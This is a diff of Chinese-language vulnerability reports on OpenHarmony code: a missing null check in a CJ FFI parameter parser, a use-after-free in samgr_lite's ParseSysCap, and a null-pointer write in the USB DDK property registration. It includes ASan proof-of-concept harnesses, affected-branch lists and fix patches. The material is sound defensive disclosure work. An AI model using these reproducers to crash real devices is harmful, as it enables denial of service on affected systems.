+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```c
-if (parameters.size <= 0 || parameters.head == nullptr) {
-    return;
-}
-```
+在 SetDataParameters 入口对 parameters.head 判空（size<=0 或 head==nullptr 直接返回）。三个调用点（ParseContextForVerifyCredential 一处、ParseContextForSetAuthenticatorProperties 两处）也应同步校验，或统一在 CJ FFI 入口层校验。补丁示例见 patch.diff。
 
-三个调用点（`ParseContextForVerifyCredential` 一处、`ParseContextForSetAuthenticatorProperties` 两处）只判了 `size != 0`，应同步补 `head` 判空，或在 CJ FFI 入口层统一校验。补丁示例见 `cases/osaccount_cj_setdataparameters_null_head/patch.diff`（镜像 `patches/osaccount_cj_setdataparameters_null_head.patch`）。
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/frameworks/appaccount/cj/src/appaccount_parameter_parse.cpp
++++ b/frameworks/appaccount/cj/src/appaccount_parameter_parse.cpp
+@@ -162,6 +162,10 @@
+ void SetDataParameters(CArrParameters parameters, WantParams &wantP)
+ {
++    // CJ 数组字段由调用方填充：size > 0 而 head 为空时直接返回，避免 parameters.head + i 解引用
++    if (parameters.size <= 0 || parameters.head == nullptr) {
++        return;
++    }
+     for (int i = 0; i < parameters.size; i++) {
+         auto head = parameters.head + i;
+         if (head->key == nullptr) {
+
+```
 
 ---
 
@@ -4799,73 +6265,255 @@ if (parameters.size <= 0 || parameters.head == nullptr) {
 | 项目 | 值 |
 |---|---|
 | 组件 | foundation/systemabilitymgr/samgr_lite |
-| 源码文件 | samgr_server/source/samgr_server.c |
-| 关键行号 | `ParseSysCap` 第 594-645 行；释放第 638 行、读取第 639 行 |
+| 源码文件 | samgr_server/source/samgr_server.c:594-645（ParseSysCap） |
+| 关键行号 | [637, 640] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-416（释放后使用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H` = 5.1） |
-| 评级依据 | 错误处理分支内先 `SAMGR_Free(impl)` 再用 `impl->name` 进日志；触发需 `VECTOR_Add` 失败（内存紧张或容量溢出），故 AC:H |
+| CWE 分类 | CWE-416 |
+
+> 源码片段（`samgr_server/source/samgr_server.c:594-645（ParseSysCap）` 关键行号 [637, 640]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-if (VECTOR_Add(&(g_server.sysCapabilitys), impl) == INVALID_INDEX) {
-    SAMGR_Free(impl);                                                     // 638 释放
-    HILOG_ERROR(HILOG_MODULE_SAMGR, "system capability %s register failed!",
-                impl->name);                                              // 639 读已释放内存
-    continue;
+    json = NULL;
+    return root;
 }
+
+static void ParseSysCap(void)
+{
+    cJSON *root = GetJsonStream();
+    if (root == NULL) {
+        HILOG_ERROR(HILOG_MODULE_SAMGR, "ParseSysCap GetJsonStream failed!");
+        return;
+    }
+    cJSON *sysCaps = cJSON_GetObjectItem(root, "systemCapability");
+    if (!cJSON_IsArray(sysCaps)) {
+        cJSON_Delete(root);
+        HILOG_ERROR(HILOG_MODULE_SAMGR, "ParseSysCap format failed!");
+        return;
+    }
+    int32_t size = cJSON_GetArraySize(sysCaps);
+    int32_t sysCapNum = 0;
+    for (int32_t i = 0; i < size; i++) {
+        if (sysCapNum >= MAX_SYSCAP_NUM) {
+            HILOG_ERROR(HILOG_MODULE_SAMGR, "ParseSycCapMap system capability exceed");
+            break;
+        }
+        cJSON *item = cJSON_GetArrayItem(sysCaps, i);
+        if (!cJSON_IsObject(item)) {
+            continue;
+        }
+        cJSON *name = cJSON_GetObjectItem(item, "name");
+        cJSON *isRegister = cJSON_GetObjectItem(item, "register-on-startup");
+        if (!cJSON_IsString(name) || !cJSON_IsBool(isRegister)) {
+            continue;
+        }
+        char *nameStr = cJSON_GetStringValue(name);
+        if (VECTOR_FindByKey(&(g_server.sysCapabilitys), nameStr) != INVALID_INDEX) {
+            HILOG_WARN(HILOG_MODULE_SAMGR, "Duplicate system capability %s register!", nameStr);
+            continue;
+        }
+        SysCapImpl *impl = (SysCapImpl *)SAMGR_Malloc(sizeof(SysCapImpl));
+        if (impl == NULL) {
+            continue;
+        }
+        if (strcpy_s(impl->name, sizeof(impl->name), cJSON_GetStringValue(name)) != EC_SUCCESS) {
+            SAMGR_Free(impl);
+            continue;
+        }
+        impl->isRegister = cJSON_IsTrue(isRegister);
+        if (VECTOR_Add(&(g_server.sysCapabilitys), impl) == INVALID_INDEX) {
+            SAMGR_Free(impl);
+            HILOG_ERROR(HILOG_MODULE_SAMGR, "system capability %s register failed!", impl->name);
+            continue;
+        }
+        sysCapNum++;
+    }
+    cJSON_Delete(root);
+}
+
 ```
 
 ### 2. 漏洞详细描述
 
-`ParseSysCap` 解析 `syscap.json` 的 `systemCapability` 数组，为每个能力分配 `SysCapImpl` 后 `VECTOR_Add` 入表。入表失败时，错误分支先 `SAMGR_Free(impl)`，紧接着的 `HILOG_ERROR` 又把 `impl->name` 作为 `%s` 实参读出——**释放与读取在同一基本块内相邻，中间无分支、无重新赋值**。
+VECTOR_Add 返回 INVALID_INDEX 错误分支里先 SAMGR_Free(impl) 再在 HILOG_ERROR 中以 impl->name 为 %s 参数——释放后读取（UAF read）。同行上方 633 行的同类分支释放后直接 continue 不触碰 impl，说明 638-639 顺序写反。
 
-同一函数第 633 行的另一处失败分支写法是对的：`SAMGR_Free(impl); continue;` 释放后不再触碰 `impl`。638-639 是顺序写反：把「释放」插在了「记录日志」之前。
+**触发条件**：ParseSysCap 遍历 systemCapability 数组，对每个能力分配 SysCapImpl 后 VECTOR_Add；当 VECTOR_Add 返回 INVALID_INDEX（扩容 SAMGR_Malloc 失败或容量溢出）时进入错误分支：SAMGR_Free(impl) 后 HILOG_ERROR 仍读取 impl->name。
 
-`SAMGR_Free` 实体就是 `free`（`samgr/adapter/posix/memory_adapter.c:25`），不是引用计数或池化回收。
-
-**触发条件（如实说明）**：`VECTOR_Add` 返回 `INVALID_INDEX` 有两条路——扩容那次 `SAMGR_Malloc` 失败，或 `vector->max + GROW_STEP` 把 int16 撑爆（需已注册 32767 个能力）。日常启动路径不可达；这是**错误处理分支本身写错**——分配失败本应被妥善处理，代码却在失败处理里读了已回收堆块。
+**影响路径**：InitializeRegistry → ParseSysCap（samgr_server.c:594-645）
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 ASan harness：ParseSysCap 函数体（samgr_server.c:594-645 逐行） + OH 原样 common.c（VECTOR_*） */
-/* trigger：注入 VECTOR_Add 首次扩容的 32 字节分配失败 -> 进入 INVALID_INDEX 分支 */
-g_fail_size = (int)(sizeof(void *) * 4);
-ParseSysCap();          // 638 释放 -> 639 以 impl->name 为 %s 读取
+/* Reproduction driver for samgr_lite ParseSysCap free-then-read (CWE-416).
+ *
+ * Case: samgr_lite_syscap_uaf
+ * Defect: systemabilitymgr_samgr_lite samgr_server/source/samgr_server.c:638-639
+ *         if (VECTOR_Add(...) == INVALID_INDEX) {
+ *             SAMGR_Free(impl);
+ *             HILOG_ERROR(..., "system capability %s register failed!", impl->name);  // reads freed impl
+ *             continue; }
+ *
+ * This file is the driver (same as tools/harness/repro/samgr_syscap/harness.c):
+ * it includes OH's ParseSysCap body verbatim (parse_syscap_body.inc, lines
+ * 594-645 of samgr_server.c) and links OH's own VECTOR code
+ * (samgr/source/common.c). cJSON/hilog/securec are shims.
+ *
+ *   ./build.sh            trigger: inject the allocation failure -> ASan UAF
+ *   ./build.sh control    no injection -> registration succeeds, exit 0
+ *   (compile: cc -g -O1 -fsanitize=address -I<harness dir> harness.c common.c -o repro)
+ */
+/* Isolated reproduction of ParseSysCap's free-then-read.
+ *
+ * Everything that is OpenHarmony code here is verbatim from the tree:
+ *   - parse_syscap_body.inc : samgr_server/source/samgr_server.c lines 594-642
+ *   - common.c              : samgr/source/common.c (the real VECTOR_* code)
+ * The cJSON tree, hilog and securec are test doubles (see cjson_shim.h).
+ *
+ * The failure branch only runs when VECTOR_Add cannot grow its array, which on
+ * a healthy heap needs either 32,764 entries or a failed allocation. The
+ * allocator below makes that allocation fail deterministically so the branch is
+ * actually executed instead of merely being read.
+ */
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#include "common.h"
+#include "cjson_shim.h"
+#include "memory_adapter.h"
+#include "securec.h"
+
+#define MAX_SYSCAP_NUM 512
+#define MAX_SYSCAP_NAME_LEN 64
+#define EC_SUCCESS 0
+
+typedef struct SysCapImpl SysCapImpl;
+struct SysCapImpl {
+    char name[MAX_SYSCAP_NAME_LEN + 1];
+    BOOL isRegister;
+};
+
+static struct {
+    Vector sysCapabilitys;
+} g_server;
+
+static void *GetSysCapName(const void *element)
+{
+    return (void *)((const SysCapImpl *)element)->name;
+}
+
+/* ---- allocator with deterministic failure injection ---- */
+int g_fail_size = -1;
+int g_alloc_calls = 0;
+
+void *SAMGR_Malloc(uint32 size)
+{
+    if (size == 0) {
+        return NULL;
+    }
+    g_alloc_calls++;
+    fprintf(stderr, "[alloc] #%d size=%u\n", g_alloc_calls, (unsigned)size);
+    if (g_fail_size >= 0 && (int)size == g_fail_size) {
+        fprintf(stderr, "[inject] refusing %u-byte allocation (call #%d)\n", size, g_alloc_calls);
+        return NULL;
+    }
+    return malloc(size);
+}
+
+void SAMGR_Free(void *buffer)
+{
+    if (buffer == NULL) {
+        return;
+    }
+    free(buffer);
+}
+
+/* ---- the JSON the server would have read from /system/etc/syscap.json ---- */
+static CjNode g_reg;
+static CjNode g_name = { CJ_STRING, "ohos.test.cap", "name", NULL, NULL };
+static CjNode g_reg = { CJ_TRUE, NULL, "register-on-startup", NULL, NULL };
+static CjNode g_item = { CJ_OBJECT, NULL, NULL, &g_name, NULL };
+static CjNode g_arr = { CJ_ARRAY, NULL, "systemCapability", &g_item, NULL };
+static CjNode g_root = { CJ_OBJECT, NULL, NULL, &g_arr, NULL };
+
+static cJSON *GetJsonStream(void)
+{
+    g_name.next = &g_reg;      /* object members chain through next */
+    g_root.child = &g_arr;
+    return &g_root;
+}
+
+#include "parse_syscap_body.inc"
+
+int main(int argc, char **argv)
+{
+    int control = (argc > 1 && strcmp(argv[1], "control") == 0);
+    g_server.sysCapabilitys = VECTOR_Make((VECTOR_Key)GetSysCapName, (VECTOR_Compare)strcmp);
+    /* VECTOR_Add's first growth asks for sizeof(void*) * GROW_STEP; refuse it so
+     * the INVALID_INDEX branch runs on the very first capability.
+     * control mode: no injection -> VECTOR_Add succeeds, branch never entered. */
+    g_fail_size = control ? -1 : (int)(sizeof(void *) * 4);
+    fprintf(stderr, "[run] ParseSysCap with growth allocation refused (size=%d)\n", g_fail_size);
+    cJSON *dbgRoot = GetJsonStream();
+    cJSON *dbgArr = cJSON_GetObjectItem(dbgRoot, "systemCapability");
+    fprintf(stderr, "[dbg] root=%p arr=%p isArray=%d size=%d\n",
+            (void *)dbgRoot, (void *)dbgArr, cJSON_IsArray(dbgArr),
+            dbgArr ? cJSON_GetArraySize(dbgArr) : -1);
+    ParseSysCap();
+    fprintf(stderr, "[run] returned without a reported error\n");
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/samgr_lite_syscap_uaf/poc.c`，脚本见 `tools/harness/repro/samgr_syscap/build.sh`。
-
-**运行结果（2026-12-15，等价 ASan）**：
-
-```
-trigger: [inject] refusing 32-byte allocation (call #2)
-         ERROR: AddressSanitizer: heap-use-after-free on address 0x507000000090
-         READ of size 2, 栈顶 ParseSysCap parse_syscap_body.inc:46 (HILOG_ERROR 行)
-         free 于 SAMGR_Free harness.c:64        -> trigger_exit=1
-control: 不注入分配失败，注册成功返回       -> control_exit=0
-```
-
-函数体与 `samgr_server.c:594-645` 逐行一致（diff 0 行），`common.c` 与 OH `samgr/source/common.c` 仅行尾不同；cJSON / hilog / securec 为测试替身。**层级为「等价 ASan」**：未在真机/镜像上运行，触发依赖分配失败注入而非真实内存压力。
+**PoC 使用方法**：
+['bash tools/harness/repro/samgr_syscap/build.sh      # trigger -> ASan heap-use-after-free', '（在 build.sh 内对照：./repro control -> exit 0）']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/systemabilitymgr/samgr_lite` 的 `samgr_server`（系统能力管理）。
-- **影响功能**：启动期 `InitializeRegistry` → `ParseSysCap` 的系统能力注册失败分支。
-- **影响版本**：v4.1 / v5.0 / v5.1 / v6.0 / v7.0 / master 分支均在位（见 IMPACT_MATRIX）。
-- **严重程度**：Medium（5.1）。读取已释放内存（非写入），后果是日志内容不可信；该块被重新分配后可能读到非法页导致 samgr 崩溃。不构成提权。
+**影响的代码模块**：foundation/systemabilitymgr/samgr_lite
+
+**影响的功能模块**：foundation/systemabilitymgr/samgr_lite · samgr_server/source
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 560c52f6a1fe 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 6 = 运行实证 1 + 符号探测 5；not_affected 0；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```c
-if (VECTOR_Add(&(g_server.sysCapabilitys), impl) == INVALID_INDEX) {
-    HILOG_ERROR(HILOG_MODULE_SAMGR, "system capability %s register failed!", impl->name);
-    SAMGR_Free(impl);          /* 先记录，再释放 */
-    continue;
-}
-```
+把 HILOG_ERROR 移到 SAMGR_Free 之前（先记录再释放）；见 cases/samgr_lite_syscap_uaf/patch.diff（镜像 patches/samgr_lite_syscap_uaf.patch）。
 
-补丁见 `cases/samgr_lite_syscap_uaf/patch.diff`（镜像 `patches/samgr_lite_syscap_uaf.patch`）。
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/systemabilitymgr/samgr_lite/samgr_server/source/samgr_server.c
++++ b/foundation/systemabilitymgr/samgr_lite/samgr_server/source/samgr_server.c
+@@ -635,8 +635,8 @@
+         }
+         impl->isRegister = cJSON_IsTrue(isRegister);
+         if (VECTOR_Add(&(g_server.sysCapabilitys), impl) == INVALID_INDEX) {
+-            SAMGR_Free(impl);
+             HILOG_ERROR(HILOG_MODULE_SAMGR, "system capability %s register failed!", impl->name);
++            SAMGR_Free(impl);
+             continue;
+         }
+         sysCapNum++;
+
+```
 
 ---
 
@@ -4875,100 +6523,190 @@ if (VECTOR_Add(&(g_server.sysCapabilitys), impl) == INVALID_INDEX) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | drivers/peripheral/usb（USB Device DDK） |
-| 源码文件 | usb/ddk/device/src/usbfn_cfg_mgr.c |
-| 关键行号 | `UsbFnCfgMgrCheckRegist` 1241-1262；`UsbFnCfgMgrRegisterProp` 1273-1281 |
+| 组件 | drivers/peripheral/usb |
+| 源码文件 | drivers/peripheral/usb/ddk/device/src/usbfn_cfg_mgr.c:1241-1262（UsbFnCfgMgrCheckRegist，形参一级指针） |
+| 关键行号 | [1273, 1281] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-476（空指针解引用）/ CWE-401（内存泄漏） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 公开 DDK 接口，用户态 IOCTL 可达；必然空指针写导致驱动域崩溃 |
+| CWE 分类 | CWE-476, CWE-401 |
+
+> 源码片段（`drivers/peripheral/usb/ddk/device/src/usbfn_cfg_mgr.c:1241-1262（UsbFnCfgMgrCheckRegist，形参一级指针）` 关键行号 [1273, 1281]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-static int32_t UsbFnCfgMgrCheckRegist(..., struct UsbFnCfgPropMgr *fnCfgPropMgr)  // 1241 一级指针
+    }
+    return NULL;
+}
+
+static int32_t UsbFnCfgMgrCheckRegist(const struct UsbFnInterface *intf, const struct UsbFnRegistInfo *registInfo,
+    uint8_t isDevProp, int32_t isRegist, struct UsbFnCfgPropMgr *fnCfgPropMgr)
 {
     if (isRegist != 0) {
-        ...
-        fnCfgPropMgr = UsbfnCfgMgrFindPropMgr(intf, registInfo->name);   // 1248 只改本地副本
+        if (isDevProp == 0) {
+            return HDF_FAILURE;
+        } else {
+            fnCfgPropMgr = UsbfnCfgMgrFindPropMgr(intf, registInfo->name);
+            if (fnCfgPropMgr == NULL) {
+                HDF_LOGE("%{public}s:%{public}s not found", __func__, registInfo->name);
+                return HDF_FAILURE;
+            }
+        }
     } else {
-        fnCfgPropMgr = UsbFnMemCalloc(sizeof(struct UsbFnCfgPropMgr));   // 1255 同上
+        fnCfgPropMgr = UsbFnMemCalloc(sizeof(struct UsbFnCfgPropMgr));
+        if (fnCfgPropMgr == NULL) {
+            HDF_LOGE("%{public}s:%{public}d UsbFnMemCalloc failed", __func__, __LINE__);
+            return HDF_FAILURE;
+        }
     }
     return HDF_SUCCESS;
 }
 
 int32_t UsbFnCfgMgrRegisterProp(const struct UsbFnInterface *intf, const struct UsbFnRegistInfo *registInfo)
 {
-    struct UsbFnCfgPropMgr *fnCfgPropMgr = NULL;                                    // 1273
-    ...
-    int32_t ret = UsbFnCfgMgrCheckRegist(intf, registInfo, isDevProp, isRegist, fnCfgPropMgr);  // 1276 传值
-    if (ret != HDF_SUCCESS) { ... return HDF_FAILURE; }
-    fnCfgPropMgr->isDevProp = isDevProp;                                            // 1281 解引用 NULL
-}
+    if (intf == NULL || registInfo == NULL || registInfo->name == NULL) {
+
 ```
 
 ### 2. 漏洞详细描述
 
-C 按值传参：被调方 `fnCfgPropMgr = ...` 改的是自己的副本，调用方仍然拿到 `NULL`。`UsbFnCfgMgrCheckRegist` 返回 `HDF_SUCCESS` 的两条路径（查找已注册对象、新分配对象）在返回前都只改了本地副本，因此**走到 1281 的每一条路径上指针都是 NULL**——必然空指针写，不是"可能"。
+UsbFnCfgMgrCheckRegist 的最后一个形参是一级指针（struct UsbFnCfgPropMgr *），函数内在 find/calloc 分支把结果赋给该形参；因 C 按值传参，调用方 fnCfgPropMgr 仍是 NULL，返回 HDF_SUCCESS 后 L1281 写 fnCfgPropMgr->isDevProp 必崩。且 calloc 的对象每次泄漏（列表唯一插入点永远到不了）。
 
-旁证：同文件 `UsbFnCfgMgrSetProp`（1397 行起）直接在调用方自己做查找、不指望 helper 回填；这个函数却把查找/分配整体交给 helper，再指望它把结果传回来。
+**触发条件**：用户态下发 USB_SERIAL_REGIST_PROP IOCTL（cdcacm.c:918）→ UsbSerialRegistProp 从 SBuf 读 propName/propValue → UsbFnRegistInterfaceProp → UsbFnCfgMgrRegisterProp：isRegist=0（列表永远空）→ CheckRegist 走 calloc 分支并返回 HDF_SUCCESS → fnCfgPropMgr 仍为 NULL → 写 isDevProp 崩。
 
-**可达性**（逐层已核）：
-
-| 层级 | 位置 | 说明 |
-|---|---|---|
-| 触发 | `gadget/function/acm/cdcacm.c:918` | `case USB_SERIAL_REGIST_PROP:` IOCTL 分支 |
-| → | `cdcacm.c:888` | `UsbSerialRegistProp` 从 SBuf 读 `propName`/`propValue` 后调 `UsbFnRegistInterfaceProp` |
-| → | `usbfn_sdk_if.c:230-236` | `UsbFnRegistInterfaceProp` → `UsbFnCfgMgrRegisterProp` |
-| → | `usbfn_cfg_mgr.c:1276` | 按值传 `fnCfgPropMgr`（NULL） |
-| → | `usbfn_cfg_mgr.c:1281` | `fnCfgPropMgr->isDevProp` 写入 0x88 偏移 → 崩溃 |
-
-`propName` / `propValue` 来自 `HdfSbufReadString(data)`，即用户态下发、长度内容不受驱动控制。
+**影响路径**：UsbFnRegistInterfaceProp（usbfn_sdk_if.c:230）← cdcacm.c:918 USB_SERIAL_REGIST_PROP ioctl → UsbSerialRegistProp（cdcacm.c:888）
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 ASan harness：5 个函数逐字取自 usbfn_cfg_mgr.c
-   (IsPropRegisted / IsDevDescProp / UsbfnCfgMgrFindPropMgr / CheckRegist / RegisterProp) */
-ri.name = "myProp";  ri.value = "1";        // 非设备描述符属性 -> isRegist=0 -> calloc 分支
-UsbFnCfgMgrRegisterProp(iface, &ri);        // 1276 传值 -> 1281 写 NULL+0x88
+/* Reproduction driver for usbfn_cfg_mgr UsbFnCfgMgrRegisterProp null write (CWE-476).
+ *
+ * Case: usbfn_cfgmgr_registerprop_null_deref
+ * Defect: drivers/peripheral/usb/ddk/device/src/usbfn_cfg_mgr.c:1276-1281
+ *         struct UsbFnCfgPropMgr *fnCfgPropMgr = NULL;
+ *         UsbFnCfgMgrCheckRegist(intf, registInfo, isDevProp, isRegist, fnCfgPropMgr);
+ *           -> assigns its own local copy (find / UsbFnMemCalloc), returns HDF_SUCCESS
+ *         fnCfgPropMgr->isDevProp = isDevProp;   // caller's pointer is still NULL
+ *
+ * Same file as tools/harness/repro/usbfn_cfg/harness.c: it includes the 5
+ * functions verbatim (extracted.inc) + DList defs from hdf_dlist.h (shim.h).
+ * Build: bash tools/harness/repro/usbfn_cfg/build.sh
+ */
+/* Equivalent ASan harness for usbfn_cfg_mgr.c:1264 UsbFnCfgMgrRegisterProp.
+ *
+ * Defect (CWE-476 + CWE-401): UsbFnCfgMgrRegisterProp declares
+ *   struct UsbFnCfgPropMgr *fnCfgPropMgr = NULL;              (L1273)
+ * and passes it *by value* to UsbFnCfgMgrCheckRegist(), which assigns its own
+ * local copy (find / UsbFnMemCalloc) and returns HDF_SUCCESS. The caller's
+ * pointer stays NULL, and L1281 does fnCfgPropMgr->isDevProp = isDevProp.
+ *
+ * This harness compiles the two functions + their helpers verbatim
+ * (extracted.inc). Only stdout/hilog/OSAL are shims.
+ *
+ *   ./build.sh            trigger: name = non-dev prop (isRegist=0 -> calloc branch)
+ *   ./build.sh control    control: name = device descriptor prop (isDevProp=1,
+ *                         isRegist->0 still goes calloc branch too... see below)
+ */
+#include "shim.h"
+
+#define USBDEV_SUBCLASS "bDeviceSubClass"
+
+static struct DListHead g_cfgEntry = {0};
+
+#include "extracted.inc"
+
+int main(int argc, char **argv)
+{
+    int control = (argc > 1 && strcmp(argv[1], "control") == 0);
+    static char ifaceStorage[64];     /* UsbFnInterface is opaque here; only its address is used */
+    const struct UsbFnInterface *iface = (const struct UsbFnInterface *)ifaceStorage;
+    struct UsbFnRegistInfo ri;
+    memset(&ri, 0, sizeof(ri));
+    ri.name = control ? NULL : "myProp";   /* control: guard path (name == NULL -> HDF_FAILURE) */
+    ri.value = "1";
+
+    fprintf(stderr, "[run] UsbFnCfgMgrRegisterProp(name=%s value=%s)\n",
+            ri.name ? ri.name : "(NULL)", ri.value);
+    fflush(stderr);
+    int32_t ret = UsbFnCfgMgrRegisterProp(iface, &ri);
+    fprintf(stderr, "[run] returned %d\n", ret);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/usbfn_cfgmgr_registerprop_null_deref/poc.c`，脚本见 `tools/harness/repro/usbfn_cfg/build.sh`。
-
-**运行结果（2026-12-15，等价 ASan）**：
-
-```
-trigger: [run] UsbFnCfgMgrRegisterProp(name=myProp value=1)
-         ERROR: AddressSanitizer: SEGV on unknown address 0x000000000088
-         WRITE memory access；栈顶 UsbFnCfgMgrRegisterProp extracted.inc:94
-         （即 usbfn_cfg_mgr.c:1281，0x88 = isDevProp 字段偏移）   -> trigger_exit=1
-control: name=NULL 命中前置守卫 -> returned -1, control_exit=0
-```
-
-**层级为「等价 ASan」**：5 个函数逐字取自 OH 源文件，DList 定义取自 `hdf_dlist.h`，HDF_LOGE / UsbFnMemCalloc 为替身；未在真机驱动域运行。
+**PoC 使用方法**：
+['bash tools/harness/repro/usbfn_cfg/build.sh          # trigger -> ASan SEGV 0x88 WRITE', 'bash tools/harness/repro/usbfn_cfg/build.sh control  # guard path -> returned -1, exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`drivers/peripheral/usb` 的 USB Device DDK（`usbfn_cfg_mgr`）。
-- **影响功能**：USB 串口（CDC-ACM）属性注册通道 `USB_SERIAL_REGIST_PROP`；该公开 API `UsbFnRegistInterfaceProp` 整体不可用。
-- **影响版本**：v5.1 / v6.0 / v7.0 / master 在位（v4.1、v5.0 为内联写法未受影响）。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。驱动域空指针写 → 崩溃；另有每次调用泄漏一个 `UsbFnCfgPropMgr` 对象（列表唯一插入点永远到不了）。
+**影响的代码模块**：drivers/peripheral/usb
+
+**影响的功能模块**：drivers/peripheral/usb · ddk/device/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 c4579da480cc 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 4 = 运行实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-把出参改为二级指针（与同文件 `AudioUsbFeatureCtlInit(..., struct AudioKcontrol **kcontrol, ...)` 的写法对齐），调用处传 `&fnCfgPropMgr`：
+把 UsbFnCfgMgrCheckRegist 的出参改为二级指针（struct UsbFnCfgPropMgr **fnCfgPropMgr），函数内解引用赋值，调用处传 &fnCfgPropMgr；或改为返回值返回指针。见 cases/usbfn_cfgmgr_registerprop_null_deref/patch.diff（镜像 patches/usbfn_cfgmgr_registerprop_null_deref.patch）。
 
-```c
-static int32_t UsbFnCfgMgrCheckRegist(..., struct UsbFnCfgPropMgr **fnCfgPropMgr)
-{
-    ...
-    *fnCfgPropMgr = UsbfnCfgMgrFindPropMgr(intf, registInfo->name);
-    if (*fnCfgPropMgr == NULL) { ... }
-    ...
-}
-int32_t ret = UsbFnCfgMgrCheckRegist(intf, registInfo, isDevProp, isRegist, &fnCfgPropMgr);
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/drivers/peripheral/usb/ddk/device/src/usbfn_cfg_mgr.c
++++ b/drivers/peripheral/usb/ddk/device/src/usbfn_cfg_mgr.c
+@@ -1239,21 +1239,21 @@
+ }
+ 
+ static int32_t UsbFnCfgMgrCheckRegist(const struct UsbFnInterface *intf, const struct UsbFnRegistInfo *registInfo,
+-    uint8_t isDevProp, int32_t isRegist, struct UsbFnCfgPropMgr *fnCfgPropMgr)
++    uint8_t isDevProp, int32_t isRegist, struct UsbFnCfgPropMgr **fnCfgPropMgr)
+ {
+     if (isRegist != 0) {
+         if (isDevProp == 0) {
+             return HDF_FAILURE;
+         } else {
+-            fnCfgPropMgr = UsbfnCfgMgrFindPropMgr(intf, registInfo->name);
+-            if (fnCfgPropMgr == NULL) {
++            *fnCfgPropMgr = UsbfnCfgMgrFindPropMgr(intf, registInfo->name);
++            if (*fnCfgPropMgr == NULL) {
+                 HDF_LOGE("%{public}s:%{public}s not found", __func__, registInfo->name);
+                 return HDF_FAILURE;
+             }
+         }
+     } else {
+-        fnCfgPropMgr = UsbFnMemCalloc(sizeof(struct UsbFnCfgPropMgr));
+-        if (fnCfgPropMgr == NULL) {
++        *fnCfgPropMgr = UsbFnMemCalloc(sizeof(struct UsbFnCfgPropMgr));
++        if (*fnCfgPropMgr == NULL) {
+             HDF_LOGE("%{public}s:%{public}d UsbFnMemCalloc failed", __func__, __LINE__);
+             return HDF_FAILURE;
+         }
+@@ -1273,7 +1273,7 @@
+     struct UsbFnCfgPropMgr *fnCfgPropMgr = NULL;
+     uint8_t isDevProp = (uint8_t)IsDevDescProp(registInfo->name);
+     int32_t isRegist = IsPropRegisted(intf, registInfo->name);
+-    int32_t ret = UsbFnCfgMgrCheckRegist(intf, registInfo, isDevProp, isRegist, fnCfgPropMgr);
++    int32_t ret = UsbFnCfgMgrCheckRegist(intf, registInfo, isDevProp, isRegist, &fnCfgPropMgr);
+     if (ret != HDF_SUCCESS) {
+         HDF_LOGE("%{public}s: UsbFnCfgMgrCheckRegist failed", __func__);
+         return HDF_FAILURE;
+
 ```
-
-补丁见 `cases/usbfn_cfgmgr_registerprop_null_deref/patch.diff`（镜像 `patches/usbfn_cfgmgr_registerprop_null_deref.patch`）。
 
 ---
 
